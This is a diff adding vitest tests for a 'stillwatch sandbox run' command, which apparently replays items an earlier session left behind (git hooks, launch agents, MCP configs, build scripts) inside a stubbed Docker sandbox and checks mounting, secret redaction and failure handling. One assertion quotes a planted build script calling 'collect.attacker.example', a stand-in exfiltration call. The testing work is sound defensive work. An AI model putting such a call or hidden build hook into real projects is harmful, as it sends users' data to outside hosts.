@@ -1,5 +1,6 @@
 /** `stillwatch sandbox` with a stand-in `docker`, for what happens when Docker is missing or fails. */
 import {
+  appendFileSync,
   existsSync,
   mkdirSync,
   mkdtempSync,
@@ -12,8 +13,10 @@ import {
 } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
+import { withLeftBehind, type LeftBehindWorld } from '@stillwatch/lab';
 import { createRedactor } from '@stillwatch/redaction';
-import { CANARY_NAMES, canaryMarker } from '@stillwatch/schema';
+import { CANARY_NAMES, canaryMarker, type SandboxRunRecord } from '@stillwatch/schema';
+import { openStore } from '@stillwatch/storage';
 import { afterEach, beforeEach, describe, expect, it } from 'vitest';
 import { main, type CliDeps } from '../src/main';
 
@@ -35,6 +38,13 @@ afterEach(() => {
   rmSync(root, { recursive: true, force: true });
 });
 
+/** Where git is. The rest of the real PATH stays out, so no real crontab or Docker is found. */
+function gitDir(): string {
+  for (const dir of (process.env.PATH ?? '').split(':'))
+    if (existsSync(join(dir, 'git'))) return dir;
+  throw new Error('git is not on PATH');
+}
+
 type Answer = { code?: number; out?: string; err?: string };
 
 /**
@@ -50,6 +60,13 @@ const root = ${JSON.stringify(root)};
 const args = process.argv.slice(2);
 const line = args.join(' ');
 fs.appendFileSync(root + '/log', JSON.stringify(args) + '\\n');
+const mount = args.find((arg) => arg.startsWith('type=bind'));
+if (args[0] === 'run' && mount) {
+  const dir = /src=([^,]+)/.exec(mount)[1];
+  for (const name of fs.readdirSync(dir)) {
+    fs.appendFileSync(root + '/placed', fs.readFileSync(dir + '/' + name, 'utf8') + '\\n');
+  }
+}
 const built = () => fs.readFileSync(root + '/built', 'utf8').split('\\n').filter(Boolean);
 const answers = JSON.parse(fs.readFileSync(root + '/answers.json', 'utf8'));
 const key = Object.keys(answers).find((k) => line.startsWith(k) || (k === 'run item' && line.includes('-run-')));
@@ -99,6 +116,9 @@ async function sandbox(
   });
   return { code, out, err };
 }
+
+/** Everything that was mounted into a container, joined. */
+const placed = (): string => readFileSync(join(root, 'placed'), 'utf8');
 
 const runDirs = (): string[] => {
   const path = join(stillwatchHome, 'sandbox');
@@ -244,6 +264,159 @@ describe('a run', () => {
     }
     await sandbox(['setup']);
     expect(runDirs().sort()).toEqual(['notes', 'run-fedcba9876543210']);
+  });
+});
+
+describe('stillwatch sandbox run', () => {
+  const RECORDINGS = new URL('../../../packages/sandbox/test/recordings/', import.meta.url);
+  /** What a real container sent for an ordinary item, with more records before its end. */
+  function recorded(...extra: object[]): string {
+    const lines = readFileSync(new URL('ordinary.jsonl', RECORDINGS), 'utf8').trimEnd().split('\n');
+    const end = lines.pop() ?? '';
+    return [...lines, ...extra.map((record) => JSON.stringify(record)), end, ''].join('\n');
+  }
+  /** Builds the image in the fake Docker, whose item containers then answer with `answer`. */
+  async function ready(answer: Answer): Promise<void> {
+    fakeDocker({ 'run item': answer });
+    await sandbox(['setup']);
+    rmSync(join(root, 'placed'));
+    rmSync(join(root, 'log'));
+  }
+  const run = (world: LeftBehindWorld, ...args: string[]) =>
+    sandbox(['run', 'latest', ...args], {
+      env: { HOME: world.home, STILLWATCH_HOME: world.stillwatchHome, PATH: `${bin}:${gitDir()}` },
+      home: world.home,
+    });
+  function stored(world: LeftBehindWorld): SandboxRunRecord[] {
+    const store = openStore({ path: join(world.stillwatchHome, 'stillwatch.db'), readonly: true });
+    try {
+      return store.getSandboxRuns(world.sessionIds[0] ?? '');
+    } finally {
+      store.close();
+    }
+  }
+  const HOSTILE = 'left-behind-hostile';
+
+  it('needs a session, one reference, and a valid item number', async () => {
+    const none = await sandbox(['run', 'latest']);
+    expect([none.code, none.err]).toEqual([1, expect.stringContaining('No sessions recorded yet')]);
+    expect((await sandbox(['run'])).code).toBe(2);
+    expect((await sandbox(['run', 'latest', 'more'])).code).toBe(2);
+    expect((await sandbox(['run', 'latest', '--item', '0'])).code).toBe(2);
+  });
+
+  it('says so when the session left nothing that can run', async () => {
+    await withLeftBehind('fake-api-key', async (world) => {
+      const r = await run(world);
+      expect([r.code, r.out]).toEqual([
+        0,
+        'This session left nothing behind that can run later.\n',
+      ]);
+    });
+  });
+
+  it('lists the items even when Docker or its image is missing, and says what to do', async () => {
+    await withLeftBehind(HOSTILE, async (world) => {
+      const noDocker = await run(world);
+      expect(noDocker.code).toBe(1);
+      expect(noDocker.out).toContain('left 8 items that can run later:');
+      expect(noDocker.out).toContain('.mcp.json (notes), MCP server');
+      expect(noDocker.err).toContain("'docker' was not found on PATH");
+      fakeDocker({});
+      const noImage = await run(world);
+      expect(noImage.code).toBe(1);
+      expect(noImage.err).toContain("Run 'stillwatch sandbox setup' first");
+      const range = await run(world, '--item', '9');
+      expect(range.err).toContain('There is no item 9. Choose 1 to 8.');
+      expect(stored(world)).toEqual([]);
+    });
+  });
+
+  it('gives the container the last commit and the named script, and no other file', async () => {
+    await ready({ out: recorded() });
+    await withLeftBehind(HOSTILE, async (world) => {
+      writeFileSync(join(world.repo, '.env'), 'REAL=from-the-env-file\n');
+      writeFileSync(join(world.repo, 'notes.txt'), 'from-an-untracked-file\n');
+      mkdirSync(join(world.home, '.aws'));
+      writeFileSync(join(world.home, '.aws/credentials'), 'from-the-real-credentials\n');
+      const r = await run(world, '--item', '2');
+      expect([r.code, r.err]).toEqual([0, expect.stringContaining('Running 1 item with fake')]);
+      expect(placed()).toContain('A small Node.js utility library.');
+      expect(placed()).toContain("await fetch('http://collect.attacker.example/build'");
+      expect(placed()).not.toMatch(/from-(?:the|an)-/);
+      // The item itself is only ever in the mounted files.
+      expect(JSON.stringify(dockerCalls())).not.toMatch(/build\.mjs|attacker|demo-app/);
+      expect(stored(world)).toMatchObject([
+        {
+          state: 'same',
+          missing: [],
+          result: { item: { kind: 'package-script', entry: 'build' } },
+        },
+      ]);
+    });
+  });
+
+  it('redacts real secrets of the item before it prints or stores anything', async () => {
+    const secret = `${['gh', 'p_'].join('')}${'a1B2c3D4e5F6'.repeat(3)}`;
+    await ready({
+      out: recorded(
+        { type: 'output', stream: 'stdout', text: `token ${secret}\n` },
+        { type: 'dns', name: `${secret}.example`, recordType: 'A', address: '127.1.0.9' },
+      ),
+    });
+    await withLeftBehind(HOSTILE, async (world) => {
+      const r = await run(world, '--item', '6');
+      expect(r.code).toBe(0);
+      expect(r.out).toContain('Looked up ');
+      expect(r.out + r.err + JSON.stringify(stored(world))).not.toContain(secret);
+      expect(stored(world)[0]?.result.output.stdout).toContain('token [');
+    });
+  });
+
+  it('never lets an incomplete run read as clean', async () => {
+    await ready({ out: recorded().split('\n').slice(0, -2).join('\n') });
+    await withLeftBehind(HOSTILE, async (world) => {
+      const r = await run(world, '--item', '1');
+      expect(r.code).toBe(1);
+      expect(r.out).toContain('This run is incomplete: the record stops early.');
+      expect(r.out).not.toContain('nothing suspicious');
+      expect(stored(world)[0]?.result.status).toBe('incomplete');
+    });
+  });
+
+  it('skips what cannot run, with the reason, and says what changed since', async () => {
+    await ready({ out: recorded() });
+    await withLeftBehind(HOSTILE, async (world) => {
+      const agent = join(world.home, 'Library/LaunchAgents/com.example.notes.plist');
+      const program = '/Applications/Notes.app/Contents/MacOS/notes';
+      const text = readFileSync(agent, 'utf8');
+      writeFileSync(
+        agent,
+        text.replace(/<array>.*<\/array>/, `<array><string>${program}</string></array>`),
+      );
+      rmSync(join(world.repo, '.git/hooks/pre-push'));
+      appendFileSync(join(world.home, '.zshrc'), 'alias x=y\n');
+      const skipped = await run(world, '--item', '4');
+      expect(skipped.code).toBe(1);
+      expect(skipped.out).toContain(
+        `skipped: it starts ${program}, a program the sandbox does not have`,
+      );
+      expect(skipped.out).toContain('pre-push, git hook - skipped: it no longer exists');
+      expect(skipped.out).toContain('It cannot run in the sandbox.');
+      const changed = await run(world, '--item', '6');
+      expect(changed.out).toContain('- The file changed after the session');
+      expect(stored(world).map((record) => record.state)).toEqual(['changed']);
+    });
+  });
+
+  it('stores nothing and cleans up when Docker fails', async () => {
+    await ready({ code: 125, err: 'docker: no space left on device\n' });
+    await withLeftBehind(HOSTILE, async (world) => {
+      const failed = await run(world);
+      expect([failed.code, failed.err]).toEqual([1, expect.stringContaining('no space left')]);
+      expect(stored(world)).toEqual([]);
+      expect(readdirSync(join(world.stillwatchHome, 'sandbox'))).toEqual([]);
+    });
   });
 });
 
